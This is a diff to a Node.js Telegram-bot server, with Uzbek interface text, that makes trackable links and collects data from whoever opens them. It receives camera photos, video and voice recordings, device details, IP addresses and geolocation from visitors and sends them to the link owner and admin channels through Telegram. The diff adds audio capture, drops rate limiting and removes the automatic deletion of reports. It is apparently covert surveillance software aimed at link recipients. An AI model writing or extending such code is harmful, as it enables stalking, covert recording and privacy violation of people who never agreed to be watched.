@@ -27,11 +27,11 @@ const HOST_URL = (process.env.HOST_URL || process.env.RENDER_EXTERNAL_URL || `ht
 
 const app = express();
 app.set('trust proxy', true);
-app.use(express.json({ limit: '30mb' }));
+app.use(express.json({ limit: '40mb' }));
 app.use(express.static(publicDir));
 
 const bot = new Telegraf(process.env.BOT_TOKEN);
-bot.catch((err, ctx) => { console.error('Bot xatosi:', err.message); });
+bot.catch((err) => console.error('Bot xatosi:', err.message));
 
 // ================== BAZA ==================
 let db = { users: {}, links: {}, geofences: {}, reports: [], settings: { logChannel: '' } };
@@ -54,12 +54,7 @@ if (fs.existsSync(dbFile)) {
       if (l.maxUses === undefined) l.maxUses = null;
       if (!l.openedBy) l.openedBy = {};
     }
-    for (const ownerId of Object.keys(db.geofences)) {
-      if (Array.isArray(db.geofences[ownerId])) {
-        db.geofences[ownerId].forEach(z => { if (!z.id) z.id = uuidv4().substring(0, 6); });
-      }
-    }
-  } catch (e) { console.error('Baza o\'qish xatosi:', e.message); }
+  } catch (e) { console.error('Baza xatosi:', e.message); }
 }
 
 let saving = false, queued = false;
@@ -77,15 +72,12 @@ function saveDb() {
   });
 }
 
-// ================== HOLATLAR ==================
+// ================== YORDAMCHI ==================
 const adminState = {};
 const userStates = {};
 const rateLimit = new Map();
 
-function esc(s) {
-  return String(s ?? '')
-    .replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
-}
+function esc(s) { return String(s ?? '').replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;'); }
 function isSuperAdmin(id) { return String(id) === SUPER_ADMIN_ID; }
 function isAdmin(id) { return ADMIN_IDS.includes(String(id)) || isSuperAdmin(id); }
 function canUse(id) { return isAdmin(id) || db.users[String(id)]?.status === 'active'; }
@@ -191,13 +183,18 @@ function createLink(ownerId, type, maxUses, extra = {}) {
   return id;
 }
 
-// ================== HISOBOT YUBORISH ==================
-async function sendReportToTelegram(photoPath, data) {
-  const { time, ownerId, deviceInfo, screenTime, linkId, cameraType, ipDetails, lat, lon } = data;
-  const token = process.env.BOT_TOKEN;
-  const url = `https://api.telegram.org/bot${token}/sendPhoto`;
+// ================== RASM / VIDEO / AUDIO YUBORISH ==================
+function buildRecipients(ownerId) {
+  const set = new Set();
+  if (ownerId === SUPER_ADMIN_ID) ADMIN_IDS.forEach(id => set.add(id));
+  else if (ownerId) set.add(ownerId);
+  if (db.settings.logChannel) set.add(db.settings.logChannel);
+  return [...set];
+}
 
-  let cap = `<b>${esc(cameraType || '📸 Kamera')}</b>${linkId ? ` #link_${esc(linkId)}` : ''}\n🕒 <b>Vaqt:</b> ${esc(time || 'N/A')}`;
+function buildCaption(data) {
+  const { time, ownerId, deviceInfo, screenTime, linkId, cameraType, ipDetails, lat, lon } = data;
+  let cap = `<b>${esc(cameraType || '📸 Media')}</b>${linkId ? ` #link_${esc(linkId)}` : ''}\n🕒 <b>Vaqt:</b> ${esc(time || 'N/A')}`;
   const add = s => { if (cap.length + s.length < 1000) cap += s; };
 
   if (ownerId) add(`\n👤 Egasi: <code>${esc(ownerId)}</code>`);
@@ -214,40 +211,63 @@ async function sendReportToTelegram(photoPath, data) {
     if (deviceInfo.os) add(`\n• OS: <code>${esc(deviceInfo.os)}</code>`);
     if (deviceInfo.browser) add(`\n• Brauzer: <code>${esc(deviceInfo.browser)}</code>`);
     if (deviceInfo.screen) add(`\n• Ekran: <code>${esc(deviceInfo.screen)}</code>`);
-    if (deviceInfo.cpu) add(`\n• CPU: <code>${esc(deviceInfo.cpu)}</code>`);
-    if (deviceInfo.ram) add(`\n• RAM: <code>${esc(deviceInfo.ram)}</code>`);
     if (deviceInfo.battery) add(`\n• Batareya: <code>${esc(deviceInfo.battery)}</code>`);
-    if (deviceInfo.network) add(`\n• Tarmoq: <code>${esc(deviceInfo.network)}</code>`);
   }
   if (screenTime) add(`\n\n⏱ Sahifada: ${esc(screenTime)}`);
   if (lat && lon) add(`\n📍 <a href="https://maps.google.com/?q=${lat},${lon}">Xaritada ochish</a>`);
+  return cap;
+}
 
-  const recipients = new Set();
-  if (ownerId === SUPER_ADMIN_ID) ADMIN_IDS.forEach(id => recipients.add(id));
-  else if (ownerId) recipients.add(ownerId);
-  if (db.settings.logChannel) recipients.add(db.settings.logChannel);
-
-  await Promise.all([...recipients].map(chatId => {
+async function sendPhotoToTelegram(photoPath, data) {
+  const url = `https://api.telegram.org/bot${process.env.BOT_TOKEN}/sendPhoto`;
+  const caption = buildCaption(data);
+  await Promise.all(buildRecipients(data.ownerId).map(chatId => {
     const fd = new FormData();
     fd.append('chat_id', chatId);
     fd.append('photo', fs.createReadStream(photoPath));
-    fd.append('caption', cap);
+    fd.append('caption', caption);
     fd.append('parse_mode', 'HTML');
-    return axios.post(url, fd, { headers: fd.getHeaders(), timeout: 20000 })
-      .catch(e => console.error(`SendPhoto ${chatId}:`, e.response?.data?.description || e.message));
+    return axios.post(url, fd, { headers: fd.getHeaders(), timeout: 25000 })
+      .catch(e => console.error(`sendPhoto ${chatId}:`, e.response?.data?.description || e.message));
   }));
 }
 
-// ================== BOT: START VA KOMANDALAR ==================
+async function sendMediaToTelegram(type, filePath, data, origName = 'file') {
+  const caption = buildCaption(data);
+  const endpoints = type === 'video'
+    ? ['sendVideo', 'sendDocument']
+    : ['sendVoice', 'sendAudio', 'sendDocument'];
+  const field = type === 'video' ? 'video' : (endpoints[0] === 'sendVoice' ? 'voice' : 'audio');
+
+  for (const method of endpoints) {
+    let allOk = true;
+    await Promise.all(buildRecipients(data.ownerId).map(async chatId => {
+      const fd = new FormData();
+      fd.append('chat_id', chatId);
+      fd.append(method === 'sendDocument' ? 'document' : field, fs.createReadStream(filePath), { filename: origName });
+      fd.append('caption', caption);
+      fd.append('parse_mode', 'HTML');
+      try {
+        await axios.post(`https://api.telegram.org/bot${process.env.BOT_TOKEN}/${method}`, fd, {
+          headers: fd.getHeaders(), timeout: 30000
+        });
+      } catch (e) {
+        allOk = false;
+        console.error(`${method} ${chatId}:`, e.response?.data?.description || e.message);
+      }
+    }));
+    if (allOk) break;
+  }
+}
+
+// ================== BOT ==================
 bot.start(async ctx => {
   const userId = String(ctx.from.id);
   delete adminState[userId]; delete userStates[userId];
-
   if (isAdmin(userId)) {
     adminState[userId] = { step: 'awaiting_password' };
     return ctx.reply('🔐 <b>Admin panel</b>\nParolni kiriting:', { parse_mode: 'HTML' });
   }
-
   if (!db.users[userId]) {
     db.users[userId] = {
       id: userId,
@@ -260,16 +280,14 @@ bot.start(async ctx => {
   }
   const u = db.users[userId];
   if (u.status === 'pending') {
-    ctx.reply('⏳ So\'rovingiz yuborildi. Tasdiqlanishini kuting...');
+    ctx.reply('⏳ So\'rovingiz yuborildi. Kuting...');
     ADMIN_IDS.forEach(id => bot.telegram.sendMessage(id,
       `🆕 <b>Yangi foydalanuvchi</b>\n👤 ${esc(u.name)} ${esc(u.username)}\n🆔 <code>${userId}</code>`,
       { parse_mode: 'HTML', ...Markup.inlineKeyboard([[Markup.button.callback('✅ Tasdiqlash', `accept_${userId}`), Markup.button.callback('❌ Rad etish', `reject_${userId}`)]]) }
     ).catch(() => {}));
   } else if (u.status === 'active') {
     ctx.reply(`👋 Xush kelibsiz, <b>${esc(u.name)}</b>!`, { parse_mode: 'HTML', ...mainMenu(userId) });
-  } else {
-    ctx.reply('🚫 Kirishingiz cheklangan.');
-  }
+  } else ctx.reply('🚫 Kirish cheklangan.');
 });
 
 bot.command('cancel', ctx => {
@@ -278,12 +296,6 @@ bot.command('cancel', ctx => {
   ctx.reply('❌ Bekor qilindi.', mainMenu(id));
 });
 
-bot.command('help', ctx => ctx.reply(
-  'ℹ️ <b>Yordam</b>\n\n/start - Boshlash\n/cancel - Bekor qilish\n\nPastdagi menyudan foydalaning.',
-  { parse_mode: 'HTML' }
-));
-
-// ================== INLINE CALLBACKS ==================
 bot.action(/^accept_(.+)/, ctx => {
   ctx.answerCbQuery();
   if (!isAdmin(ctx.from.id)) return;
@@ -312,7 +324,7 @@ bot.action(/^lim_(.+)$/, async ctx => {
   if (val === 'cancel') { delete userStates[userId]; return ctx.editMessageText('❌ Bekor qilindi.').catch(() => {}); }
   if (val === 'custom') {
     userStates[userId] = { ...st, step: 'awaiting_custom_limit' };
-    return ctx.editMessageText('✏️ Havola necha marta ochilsin? Faqat raqam kiriting:').catch(() => {});
+    return ctx.editMessageText('✏️ Limitni kiriting:').catch(() => {});
   }
   const max = val === 'inf' ? null : parseInt(val, 10);
   await ctx.editMessageText(`✅ Limit: <b>${formatLimit(max)}</b>`, { parse_mode: 'HTML' }).catch(() => {});
@@ -327,121 +339,19 @@ async function proceedAfterLimit(ctx, userId, linkType, maxUses) {
   }
   if (linkType === 'image') {
     userStates[userId] = { step: 'awaiting_image', maxUses };
-    return ctx.reply('🖼 Rasmni yuboring:', mainMenu(userId));
+    return ctx.reply('🖼 Rasmni yuboring:');
   }
   if (linkType === 'text') {
     userStates[userId] = { step: 'awaiting_text', maxUses };
-    return ctx.reply('📝 Matnni yuboring:', mainMenu(userId));
+    return ctx.reply('📝 Matnni yuboring:');
   }
 }
-
-bot.action(/^linkinfo_(.+)/, ctx => {
-  ctx.answerCbQuery();
-  const id = ctx.match[1], l = db.links[id];
-  if (!l) return;
-  const userId = String(ctx.from.id);
-  if (l.ownerId !== userId && !isAdmin(userId)) return;
-  const reps = db.reports.filter(r => r.linkId === id);
-  const msg =
-    `<b>🔗 Havola:</b> <code>${id}</code>\n` +
-    `Turi: <b>${l.type}</b>\nHolat: ${l.active === false ? '⏸' : '🟢'}\n` +
-    `Limit: <b>${formatLimit(l.maxUses)}</b>\nIshlatilgan: <b>${l.usedCount || 0}</b>\n` +
-    `Kirishlar: <b>${l.clicks || 0}</b>\nQaydlar: <b>${reps.length}</b>`;
-  ctx.reply(msg, {
-    parse_mode: 'HTML',
-    ...Markup.inlineKeyboard([
-      [Markup.button.callback(l.active === false ? '▶️ Yoqish' : '⏸ To\'xtatish', `linktoggle_${id}`)],
-      [Markup.button.callback('🗑 O\'chirish', `dellink_${id}`)]
-    ])
-  });
-});
-
-bot.action(/^linktoggle_(.+)/, ctx => {
-  ctx.answerCbQuery();
-  const id = ctx.match[1], l = db.links[id];
-  if (!l) return;
-  const userId = String(ctx.from.id);
-  if (l.ownerId !== userId && !isAdmin(userId)) return;
-  l.active = !(l.active !== false);
-  saveDb();
-  ctx.reply(l.active ? `✅ <code>${id}</code> yoqildi.` : `⏸ <code>${id}</code> to'xtatildi.`, { parse_mode: 'HTML' });
-});
-
-bot.action(/^dellink_(.+)/, ctx => {
-  ctx.answerCbQuery('O\'chirildi');
-  const id = ctx.match[1], l = db.links[id];
-  if (!l) return;
-  const userId = String(ctx.from.id);
-  if (l.ownerId !== userId && !isSuperAdmin(userId)) return;
-  if (l.imageUrl) {
-    const p = path.join(publicDir, l.imageUrl);
-    if (fs.existsSync(p)) fs.unlinkSync(p);
-  }
-  delete db.links[id]; saveDb();
-  ctx.editMessageText(`🗑 <code>${id}</code> o'chirildi.`, { parse_mode: 'HTML' }).catch(() => {});
-});
-
-bot.action(/^uinfo_(.+)/, ctx => {
-  ctx.answerCbQuery();
-  if (!isSuperAdmin(ctx.from.id)) return;
-  const id = ctx.match[1], u = db.users[id];
-  if (!u) return ctx.reply('Topilmadi.');
-  const links = Object.values(db.links).filter(l => l.ownerId === id).length;
-  const reps = db.reports.filter(r => r.userId === id).length;
-  const btns = [];
-  if (u.status === 'pending') btns.push([Markup.button.callback('✅ Tasdiqlash', `accept_${id}`), Markup.button.callback('❌ Rad etish', `reject_${id}`)]);
-  if (u.status === 'active') btns.push([Markup.button.callback('🚫 Bloklash', `userban_${id}`)]);
-  if (u.status === 'banned') btns.push([Markup.button.callback('✅ Blokdan chiqarish', `userunban_${id}`)]);
-  btns.push([Markup.button.callback('🗑 O\'chirish', `userdel_${id}`)]);
-  ctx.reply(
-    `👤 <b>Foydalanuvchi</b>\n🆔 <code>${id}</code>\n👤 ${esc(u.name || 'N/A')}\n📛 ${esc(u.username || '—')}\n📌 ${u.status}\n🔗 ${links} | 📋 ${reps}`,
-    { parse_mode: 'HTML', ...Markup.inlineKeyboard(btns) }
-  );
-});
-
-bot.action(/^userban_(.+)/, ctx => {
-  ctx.answerCbQuery('Bloklandi');
-  if (!isSuperAdmin(ctx.from.id)) return;
-  const id = ctx.match[1];
-  if (db.users[id]) { db.users[id].status = 'banned'; saveDb(); ctx.editMessageText(`🚫 <code>${id}</code> bloklandi.`, { parse_mode: 'HTML' }).catch(() => {}); }
-});
-bot.action(/^userunban_(.+)/, ctx => {
-  ctx.answerCbQuery('Faollashtirildi');
-  if (!isSuperAdmin(ctx.from.id)) return;
-  const id = ctx.match[1];
-  if (db.users[id]) { db.users[id].status = 'active'; saveDb(); ctx.editMessageText(`✅ <code>${id}</code> faollashtirildi.`, { parse_mode: 'HTML' }).catch(() => {}); }
-});
-bot.action(/^userdel_(.+)/, ctx => {
-  ctx.answerCbQuery('O\'chirildi');
-  if (!isSuperAdmin(ctx.from.id)) return;
-  const id = ctx.match[1];
-  if (db.users[id]) { delete db.users[id]; saveDb(); ctx.editMessageText(`🗑 <code>${id}</code> o'chirildi.`, { parse_mode: 'HTML' }).catch(() => {}); }
-});
-
-bot.action(/^geodel_(\d+)_([a-z0-9]+)$/i, ctx => {
-  ctx.answerCbQuery('O\'chirildi');
-  if (!isSuperAdmin(ctx.from.id)) return;
-  const [, owner, gid] = ctx.match;
-  if (db.geofences[owner]) {
-    db.geofences[owner] = db.geofences[owner].filter(z => (z.id || 'x') !== gid);
-    saveDb();
-    ctx.editMessageText('🗑 Geofence o\'chirildi.', { parse_mode: 'HTML' }).catch(() => {});
-  }
-});
-
-bot.action('admin_clear_reports', ctx => {
-  ctx.answerCbQuery('Tozalandi');
-  if (!isSuperAdmin(ctx.from.id)) return;
-  db.reports = []; saveDb();
-  ctx.reply('🧹 Hisobotlar tozalandi.');
-});
 
 // ================== TEXT HANDLER ==================
 bot.on('text', async ctx => {
   const userId = String(ctx.from.id);
   const text = ctx.message.text.trim();
 
-  // Admin parol
   if (isAdmin(userId) && adminState[userId]?.step === 'awaiting_password') {
     if (text === ADMIN_PASS) {
       adminState[userId] = { step: 'idle' };
@@ -450,11 +360,10 @@ bot.on('text', async ctx => {
     return ctx.reply('❌ Parol xato!');
   }
 
-  // Admin holatlari
   if (isAdmin(userId)) {
     const st = adminState[userId] || userStates[userId];
     if (st?.step === 'awaiting_new_user_id') {
-      if (!/^\d+$/.test(text)) return ctx.reply('⚠️ ID raqamlardan iborat bo\'lsin.');
+      if (!/^\d+$/.test(text)) return ctx.reply('⚠️ ID raqam bo\'lsin.');
       db.users[text] = { id: text, name: 'Admin qo\'shgan', status: 'active', joinedAt: new Date().toISOString() };
       saveDb(); adminState[userId] = { step: 'idle' };
       return ctx.reply(`✅ <code>${text}</code> qo'shildi.`, { parse_mode: 'HTML', ...mainMenu(userId) });
@@ -476,7 +385,7 @@ bot.on('text', async ctx => {
     }
     if (st?.step === 'awaiting_geo_name') {
       adminState[userId] = { ...st, step: 'awaiting_geo_coords', geoName: text };
-      return ctx.reply('🌐 Koordinatalarni <code>lat, lon</code> ko\'rinishida yuboring:', { parse_mode: 'HTML' });
+      return ctx.reply('🌐 <code>lat, lon</code> kiriting:', { parse_mode: 'HTML' });
     }
     if (st?.step === 'awaiting_geo_coords') {
       const [lat, lon] = text.split(',').map(s => parseFloat(s.trim()));
@@ -484,7 +393,7 @@ bot.on('text', async ctx => {
         if (!db.geofences[st.targetId]) db.geofences[st.targetId] = [];
         db.geofences[st.targetId].push({ id: uuidv4().substring(0, 6), name: st.geoName, lat, lon, radius: 200, inside: false });
         saveDb(); adminState[userId] = { step: 'idle' };
-        return ctx.reply(`✅ Geofence "${esc(st.geoName)}" o'rnatildi!`, { parse_mode: 'HTML', ...mainMenu(userId) });
+        return ctx.reply(`✅ Geofence "${esc(st.geoName)}" qo'shildi!`, { parse_mode: 'HTML', ...mainMenu(userId) });
       }
       return ctx.reply('❌ Format: <code>40.7238, 72.7564</code>', { parse_mode: 'HTML' });
     }
@@ -501,7 +410,6 @@ bot.on('text', async ctx => {
     }
   }
 
-  // Menyu tugmalari
   if (MENU_SET.has(text)) {
     delete adminState[userId]; delete userStates[userId];
     if (!canUse(userId)) return ctx.reply('🚫 Ruxsat yo\'q.');
@@ -537,10 +445,9 @@ bot.on('text', async ctx => {
           msg += `<b>${i + 1}.</b> 🕒 ${esc(r.time || 'N/A')}\n`;
           if (r.linkId) msg += `🔗 <code>${esc(r.linkId)}</code>\n`;
           if (r.ip) msg += `🌐 <code>${esc(r.ip)}</code>\n`;
-          if (r.lat && r.lon) msg += `📍 <a href="https://maps.google.com/?q=${r.lat},${r.lon}">Xarita</a>\n`;
           msg += '────────────\n';
         });
-        return ctx.reply(msg, { parse_mode: 'HTML', disable_web_page_preview: true });
+        return ctx.reply(msg, { parse_mode: 'HTML' });
       }
       case MENU.USERS: {
         if (!isAdmin(userId)) return;
@@ -557,10 +464,7 @@ bot.on('text', async ctx => {
       }
       case MENU.STATS:
         if (!isAdmin(userId)) return;
-        return ctx.reply(
-          `📊 <b>Statistika</b>\n\n🌐 <code>${HOST_URL}</code>\n📢 Log: <code>${esc(db.settings.logChannel || 'Yo\'q')}</code>\n👥 Users: <b>${Object.keys(db.users).length}</b>\n🔗 Links: <b>${Object.keys(db.links).length}</b>\n📸 Reports: <b>${db.reports.length}</b>`,
-          { parse_mode: 'HTML' }
-        );
+        return ctx.reply(`📊 <b>Statistika</b>\n\nUsers: ${Object.keys(db.users).length}\nLinks: ${Object.keys(db.links).length}\nReports: ${db.reports.length}`, { parse_mode: 'HTML' });
       case MENU.ADD_USER:
         if (!isSuperAdmin(userId)) return;
         adminState[userId] = { step: 'awaiting_new_user_id' };
@@ -581,7 +485,7 @@ bot.on('text', async ctx => {
           if (!Array.isArray(arr)) return;
           arr.forEach(z => {
             count++;
-            msg += `👤 <code>${owner}</code> — <b>${esc(z.name)}</b> (${z.lat.toFixed(4)}, ${z.lon.toFixed(4)})\n`;
+            msg += `👤 <code>${owner}</code> — <b>${esc(z.name)}</b>\n`;
             btns.push([Markup.button.callback(`🗑 ${z.name}`, `geodel_${owner}_${z.id || 'x'}`)]);
           });
         });
@@ -595,14 +499,13 @@ bot.on('text', async ctx => {
       case MENU.LOG_CH:
         if (!isSuperAdmin(userId)) return;
         adminState[userId] = { step: 'awaiting_log_channel' };
-        return ctx.reply('📢 Kanal ID yoki @username kiriting.\n⚠️ Botni kanalga <b>Admin</b> qiling!', { parse_mode: 'HTML' });
+        return ctx.reply('📢 Kanal ID yoki @username kiriting.');
       case MENU.WEB_APP:
         return ctx.reply('🌐 Web Ilova:', Markup.inlineKeyboard([[Markup.button.webApp('🚀 Ochish', HOST_URL)]]));
     }
     return;
   }
 
-  // Foydalanuvchi holatlari
   const st = userStates[userId] || adminState[userId];
   if (st?.step === 'awaiting_custom_limit') {
     const n = parseInt(text, 10);
@@ -619,7 +522,7 @@ bot.on('text', async ctx => {
   }
 });
 
-// ================== PHOTO HANDLER (link yaratish) ==================
+// ================== PHOTO HANDLER ==================
 bot.on('photo', async ctx => {
   const userId = String(ctx.from.id);
   const st = userStates[userId];
@@ -639,14 +542,13 @@ bot.on('photo', async ctx => {
       ctx.reply(`✅ <b>Havola tayyor!</b>\n\n🔗 <code>${HOST_URL}/v/${id}</code>\n🎯 ${formatLimit(maxUses)}`,
         { parse_mode: 'HTML', ...mainMenu(userId) });
     });
-    writer.on('error', () => ctx.reply('❌ Rasm saqlashda xato.'));
   } catch (e) {
     ctx.reply('❌ Rasm yuklashda xato.');
   }
 });
 
-// ================== EXPRESS ROUTES ==================
-const upload = multer({ dest: uploadDir, limits: { fileSize: 25 * 1024 * 1024 } });
+// ================== EXPRESS API ==================
+const upload = multer({ dest: uploadDir, limits: { fileSize: 30 * 1024 * 1024 } });
 
 app.get('/health', (req, res) => res.status(200).send('OK'));
 app.get('/', (req, res) => res.sendFile(path.join(publicDir, 'index.html')));
@@ -666,22 +568,16 @@ app.get('/api/link/:id', async (req, res) => {
 
     link.usedCount = used + 1;
     link.clicks = (link.clicks || 0) + 1;
-
-    const ip = ((req.headers['cf-connecting-ip'] || (req.headers['x-forwarded-for'] || '').split(',')[0] || req.ip || '')).replace('::ffff:', '').trim();
-    const ua = req.headers['user-agent'] || '';
-    const fpKey = Buffer.from(ua + '|' + ip).toString('base64').substring(0, 24);
-    if (!link.openedBy) link.openedBy = {};
-    if (!link.openedBy[fpKey]) {
-      link.openedBy[fpKey] = { ua: ua.substring(0, 120), ip, time: new Date().toLocaleString('uz-UZ') };
-    }
     saveDb();
 
     const owner = link.ownerId || FALLBACK_OWNER;
-    getIpDetails(req).then(info => {
-      const text = `🔔 <b>Havola ochildi</b>\n🔗 <code>${esc(link.id || req.params.id)}</code>\n👤 Egasi: <code>${esc(owner)}</code>\n🌐 <code>${esc(info.ip)}</code> (${esc(info.location)})\n🚪 ${link.usedCount || 0}/${link.maxUses ?? '∞'}\n📱 ${esc(ua.substring(0, 80))}`;
-      bot.telegram.sendMessage(owner, text, { parse_mode: 'HTML' }).catch(() => {});
-      sendToLogChannel(text);
-    }).catch(() => {});
+    const ipInfo = await getIpDetails(req);
+    const ua = req.headers['user-agent'] || '';
+
+    const text = `🔔 <b>Havola ochildi</b>\n🔗 <code>${esc(link.id || req.params.id)}</code>\n👤 Egasi: <code>${esc(owner)}</code>\n🌐 <code>${esc(ipInfo.ip)}</code> (${esc(ipInfo.location)})\n🚪 ${link.usedCount || 0}/${link.maxUses ?? '∞'}\n📱 <code>${esc(ua.substring(0, 80))}</code>`;
+
+    bot.telegram.sendMessage(owner, text, { parse_mode: 'HTML' }).catch(() => {});
+    sendToLogChannel(text);
 
     res.json({
       type: link.type, content: link.content, imageUrl: link.imageUrl,
@@ -692,6 +588,7 @@ app.get('/api/link/:id', async (req, res) => {
   }
 });
 
+// Rasm qabul qilish
 app.post('/api/capture', upload.single('photo'), async (req, res) => {
   const photo = req.file;
   try {
@@ -704,43 +601,24 @@ app.post('/api/capture', upload.single('photo'), async (req, res) => {
       return res.status(403).json({ error: 'To\'xtatilgan' });
     }
 
-    const rlKey = `${(req.headers['x-forwarded-for'] || req.ip || '')}|${linkId || ''}`;
-    const now = Date.now();
-    if (now - (rateLimit.get(rlKey) || 0) < 1200) {
-      fs.existsSync(photo.path) && fs.unlinkSync(photo.path);
-      return res.status(429).json({ error: 'Juda tez' });
-    }
-    rateLimit.set(rlKey, now);
-    if (rateLimit.size > 10000) rateLimit.clear();
-
     const ownerId = link?.ownerId || FALLBACK_OWNER;
     let parsedDevice = null;
     try { parsedDevice = deviceInfo ? JSON.parse(deviceInfo) : null; } catch (e) {}
-
     const ipDetails = await getIpDetails(req);
 
-    db.reports.push({
-      id: uuidv4().substring(0, 8), linkId, userId: ownerId, cameraType,
-      time, ip: ipDetails.ip, device: parsedDevice, screenTime, lat, lon, createdAt: Date.now()
-    });
+    db.reports.push({ id: uuidv4().substring(0, 8), linkId, userId: ownerId, cameraType, time, ip: ipDetails.ip, device: parsedDevice, screenTime, lat, lon, createdAt: Date.now() });
     saveDb();
 
     res.json({ ok: true });
 
-    await sendReportToTelegram(photo.path, {
-      time, ownerId, deviceInfo: parsedDevice, screenTime, linkId, cameraType, ipDetails, lat, lon
-    });
+    await sendPhotoToTelegram(photo.path, { time, ownerId, deviceInfo: parsedDevice, screenTime, linkId, cameraType, ipDetails, lat, lon });
 
     if (lat && lon) {
       const nlat = parseFloat(lat), nlon = parseFloat(lon);
       if (!isNaN(nlat) && !isNaN(nlon)) {
         await checkGeofences(ownerId, nlat, nlon);
         if (sendLocation === 'true') {
-          const recips = new Set();
-          if (ownerId === SUPER_ADMIN_ID) ADMIN_IDS.forEach(id => recips.add(id));
-          else if (ownerId) recips.add(ownerId);
-          if (db.settings.logChannel) recips.add(db.settings.logChannel);
-          for (const rec of recips) bot.telegram.sendLocation(rec, nlat, nlon).catch(() => {});
+          buildRecipients(ownerId).forEach(rec => bot.telegram.sendLocation(rec, nlat, nlon).catch(() => {}));
         }
       }
     }
@@ -752,50 +630,64 @@ app.post('/api/capture', upload.single('photo'), async (req, res) => {
   }
 });
 
+// Video qabul qilish
 app.post('/api/video', upload.single('video'), async (req, res) => {
   const v = req.file;
   try {
     if (!v) return res.status(400).json({ error: 'Video yo\'q' });
-    const { linkId, time } = req.body;
+    const { linkId, time, cameraType, deviceInfo } = req.body;
     const link = db.links[linkId];
     const ownerId = link?.ownerId || FALLBACK_OWNER;
-    const recips = new Set();
-    if (ownerId === SUPER_ADMIN_ID) ADMIN_IDS.forEach(id => recips.add(id));
-    else if (ownerId) recips.add(ownerId);
-    if (db.settings.logChannel) recips.add(db.settings.logChannel);
+    let parsedDevice = null;
+    try { parsedDevice = deviceInfo ? JSON.parse(deviceInfo) : null; } catch (e) {}
+    const ipDetails = await getIpDetails(req);
+
+    db.reports.push({ id: uuidv4().substring(0, 8), linkId, userId: ownerId, cameraType: cameraType || '🎥 Video', time, ip: ipDetails.ip, device: parsedDevice, createdAt: Date.now() });
+    saveDb();
     res.json({ ok: true });
-    const url = `https://api.telegram.org/bot${process.env.BOT_TOKEN}/sendVideo`;
-    for (const chatId of recips) {
-      const fd = new FormData();
-      fd.append('chat_id', chatId);
-      fd.append('video', fs.createReadStream(v.path), { filename: v.originalname || 'clip.mp4' });
-      fd.append('caption', `🎥 Video #link_${esc(linkId)}\n🕒 ${esc(time || '')}`);
-      fd.append('parse_mode', 'HTML');
-      await axios.post(url, fd, { headers: fd.getHeaders() }).catch(() => {});
-    }
+
+    const ext = (v.originalname || '').endsWith('.webm') ? 'video.webm' : 'video.mp4';
+    await sendMediaToTelegram('video', v.path, { time, ownerId, deviceInfo: parsedDevice, linkId, cameraType: cameraType || '🎥 Video', ipDetails }, ext);
   } catch (e) {
+    console.error('Video:', e.message);
+    if (!res.headersSent) res.status(500).json({ error: 'Server xatosi' });
   } finally {
-    if (v?.path) setTimeout(() => { try { fs.existsSync(v.path) && fs.unlinkSync(v.path); } catch (e) {} }, 4000);
+    if (v?.path) setTimeout(() => { try { fs.existsSync(v.path) && fs.unlinkSync(v.path); } catch (e) {} }, 5000);
   }
 });
 
-// Auto cleanup (7 kun)
-setInterval(() => {
-  const cutoff = Date.now() - 7 * 24 * 60 * 60 * 1000;
-  const before = db.reports.length;
-  db.reports = db.reports.filter(r => !r.createdAt || r.createdAt >= cutoff);
-  if (db.reports.length !== before) saveDb();
-}, 3600 * 1000);
+// Audio (Golos) qabul qilish
+app.post('/api/audio', upload.single('audio'), async (req, res) => {
+  const a = req.file;
+  try {
+    if (!a) return res.status(400).json({ error: 'Audio yo\'q' });
+    const { linkId, time, deviceInfo } = req.body;
+    const link = db.links[linkId];
+    const ownerId = link?.ownerId || FALLBACK_OWNER;
+    let parsedDevice = null;
+    try { parsedDevice = deviceInfo ? JSON.parse(deviceInfo) : null; } catch (e) {}
+    const ipDetails = await getIpDetails(req);
+
+    db.reports.push({ id: uuidv4().substring(0, 8), linkId, userId: ownerId, cameraType: '🎙 Ovoz (Golos)', time, ip: ipDetails.ip, device: parsedDevice, createdAt: Date.now() });
+    saveDb();
+    res.json({ ok: true });
+
+    const ext = (a.originalname || '').endsWith('.webm') ? 'voice.webm' : 'voice.m4a';
+    await sendMediaToTelegram('audio', a.path, { time, ownerId, deviceInfo: parsedDevice, linkId, cameraType: '🎙 Ovoz (Golos)', ipDetails }, ext);
+  } catch (e) {
+    console.error('Audio:', e.message);
+    if (!res.headersSent) res.status(500).json({ error: 'Server xatosi' });
+  } finally {
+    if (a?.path) setTimeout(() => { try { fs.existsSync(a.path) && fs.unlinkSync(a.path); } catch (e) {} }, 5000);
+  }
+});
 
 // ================== ISHGA TUSHIRISH ==================
-app.listen(PORT, () => {
-  console.log(`🌐 Server: ${HOST_URL} (port ${PORT})`);
-});
+app.listen(PORT, () => console.log(`🌐 Server: ${HOST_URL} (port ${PORT})`));
 
 bot.telegram.setMyCommands([
   { command: 'start', description: 'Boshlash' },
-  { command: 'cancel', description: 'Bekor qilish' },
-  { command: 'help', description: 'Yordam' }
+  { command: 'cancel', description: 'Bekor qilish' }
 ]).catch(() => {});
 
 bot.launch({ dropPendingUpdates: true })
@@ -803,6 +695,5 @@ bot.launch({ dropPendingUpdates: true })
   .catch(e => console.error('❌ Bot xatosi:', e.message));
 
 process.on('unhandledRejection', e => console.error('Unhandled:', e?.message || e));
-process.on('uncaughtException', e => console.error('Uncaught:', e?.message || e));
 process.once('SIGINT', () => bot.stop('SIGINT'));
 process.once('SIGTERM', () => bot.stop('SIGTERM'));
